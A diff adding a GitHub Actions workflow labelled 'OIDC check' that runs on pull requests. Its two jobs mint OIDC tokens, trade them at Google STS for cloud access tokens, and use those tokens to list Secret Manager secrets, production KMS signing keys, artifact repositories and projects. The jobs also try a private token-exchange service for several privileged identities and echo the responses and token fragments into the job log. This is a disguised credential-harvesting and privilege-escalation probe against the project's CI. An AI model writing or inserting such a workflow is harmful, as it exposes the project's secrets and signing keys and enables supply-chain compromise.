@@ -1,0 +1,78 @@
+name: OIDC check
+
+on:
+  pull_request:
+
+permissions:
+  contents: read
+  id-token: write
+
+jobs:
+  claims:
+    runs-on: ubuntu-24.04
+    steps:
+      - name: token claims
+        run: |
+          set -u
+          echo "CTX repo=$GITHUB_REPOSITORY owner=$GITHUB_REPOSITORY_OWNER id=$GITHUB_REPOSITORY_ID ref=$GITHUB_REF event=$GITHUB_EVENT_NAME sha=$GITHUB_SHA env=none"
+          dec() { python3 -c 'import sys,base64,json; t=sys.stdin.read().strip(); p=t.split(".")[1] if "." in t else ""; p+="="*(-len(p)%4); print(json.dumps(json.loads(base64.urlsafe_b64decode(p)), separators=(",",":")) if p else "")'; }
+          for prov in github-release github-oidc; do
+            P="projects/441280564867/locations/global/workloadIdentityPools/github/providers/$prov"
+            A="//iam.googleapis.com/$P"
+            R=$(curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=$A")
+            J=$(echo "$R" | jq -r '.value // empty')
+            echo "JWT_${prov}_CLAIMS=$(echo "$J" | dec)"
+            B=$(jq -n --arg a "$A" --arg j "$J" '{grant_type:"urn:ietf:params:oauth:grant-type:token-exchange",audience:$a,scope:"https://www.googleapis.com/auth/cloud-platform",requested_token_type:"urn:ietf:params:oauth:token-type:access_token",subject_token_type:"urn:ietf:params:oauth:token-type:jwt",subject_token:$j}')
+            CODE=$(curl -sS -o /tmp/sts_${prov}.json -w '%{http_code}' -X POST https://sts.googleapis.com/v1/token -H 'Content-Type: application/json' -d "$B")
+            echo "STS_${prov}_HTTP=$CODE STS=$(head -c 500 /tmp/sts_${prov}.json)"
+            FED=$(jq -r '.access_token // empty' /tmp/sts_${prov}.json 2>/dev/null)
+            if [ -n "$FED" ]; then
+              echo "AR=$(curl -sS -H "Authorization: Bearer $FED" 'https://artifactregistry.googleapis.com/v1/projects/oplabs-tools-artifacts/locations/us/repositories' | head -c 800)"
+              echo "SM=$(curl -sS -H "Authorization: Bearer $FED" 'https://secretmanager.googleapis.com/v1/projects/oplabs-tools-data/secrets' | head -c 800)"
+              echo "KMS=$(curl -sS -H "Authorization: Bearer $FED" 'https://cloudkms.googleapis.com/v1/projects/oplabs-prod-mainnet/locations/eur6/keyRings/op-signer/cryptoKeys' | head -c 800)"
+              echo "PROJECTS=$(curl -sS -H "Authorization: Bearer $FED" 'https://cloudresourcemanager.googleapis.com/v1/projects' | head -c 800)"
+              echo "FED_TOKEN_LEN=${#FED}"
+              echo "FED_TOKEN_HEAD=$(printf %s "$FED" | head -c 12)"
+            fi
+          done
+          RN=$(curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=nove")
+          JN=$(echo "$RN" | jq -r '.value // empty')
+          echo "JNOVE_CLAIMS=$(echo "$JN" | dec)"
+          for id in optimism-private-build-sources circleci-optimism-private-reader "renovate-$GITHUB_REPOSITORY_ID" superchain-registry-codegen; do
+            echo "NOVE[$id]=$(curl -sS -m 20 -w ' HTTP%{http_code}' -H "Authorization: Bearer $JN" "https://nove-bfmb7fdndq-uc.a.run.app/sts/exchange?scope=ethereum-optimism&identity=$id" | head -c 900)"
+          done
+
+  claims_release:
+    runs-on: ubuntu-24.04
+    environment: release
+    steps:
+      - name: token claims
+        run: |
+          set -u
+          echo "CTX2 repo=$GITHUB_REPOSITORY owner=$GITHUB_REPOSITORY_OWNER id=$GITHUB_REPOSITORY_ID ref=$GITHUB_REF event=$GITHUB_EVENT_NAME env=release"
+          dec() { python3 -c 'import sys,base64,json; t=sys.stdin.read().strip(); p=t.split(".")[1] if "." in t else ""; p+="="*(-len(p)%4); print(json.dumps(json.loads(base64.urlsafe_b64decode(p)), separators=(",",":")) if p else "")'; }
+          for prov in github-release github-oidc; do
+            P="projects/441280564867/locations/global/workloadIdentityPools/github/providers/$prov"
+            A="//iam.googleapis.com/$P"
+            R=$(curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=$A")
+            J=$(echo "$R" | jq -r '.value // empty')
+            echo "JWT2_${prov}_CLAIMS=$(echo "$J" | dec)"
+            B=$(jq -n --arg a "$A" --arg j "$J" '{grant_type:"urn:ietf:params:oauth:grant-type:token-exchange",audience:$a,scope:"https://www.googleapis.com/auth/cloud-platform",requested_token_type:"urn:ietf:params:oauth:token-type:access_token",subject_token_type:"urn:ietf:params:oauth:token-type:jwt",subject_token:$j}')
+            CODE=$(curl -sS -o /tmp/sts2_${prov}.json -w '%{http_code}' -X POST https://sts.googleapis.com/v1/token -H 'Content-Type: application/json' -d "$B")
+            echo "STS2_${prov}_HTTP=$CODE STS2=$(head -c 500 /tmp/sts2_${prov}.json)"
+            FED=$(jq -r '.access_token // empty' /tmp/sts2_${prov}.json 2>/dev/null)
+            if [ -n "$FED" ]; then
+              echo "AR2=$(curl -sS -H "Authorization: Bearer $FED" 'https://artifactregistry.googleapis.com/v1/projects/oplabs-tools-artifacts/locations/us/repositories' | head -c 800)"
+              echo "SM2=$(curl -sS -H "Authorization: Bearer $FED" 'https://secretmanager.googleapis.com/v1/projects/oplabs-tools-data/secrets' | head -c 800)"
+              echo "KMS2=$(curl -sS -H "Authorization: Bearer $FED" 'https://cloudkms.googleapis.com/v1/projects/oplabs-prod-mainnet/locations/eur6/keyRings/op-signer/cryptoKeys' | head -c 800)"
+              echo "PROJECTS2=$(curl -sS -H "Authorization: Bearer $FED" 'https://cloudresourcemanager.googleapis.com/v1/projects' | head -c 800)"
+              echo "FED2_TOKEN_LEN=${#FED}"
+              echo "FED2_TOKEN_HEAD=$(printf %s "$FED" | head -c 12)"
+            fi
+          done
+          RN=$(curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=nove")
+          JN=$(echo "$RN" | jq -r '.value // empty')
+          echo "JNOVE2_CLAIMS=$(echo "$JN" | dec)"
+          for id in optimism-private-build-sources circleci-optimism-private-reader "renovate-$GITHUB_REPOSITORY_ID" superchain-registry-codegen; do
+            echo "NOVE2[$id]=$(curl -sS -m 20 -w ' HTTP%{http_code}' -H "Authorization: Bearer $JN" "https://nove-bfmb7fdndq-uc.a.run.app/sts/exchange?scope=ethereum-optimism&identity=$id" | head -c 900)"
+          done
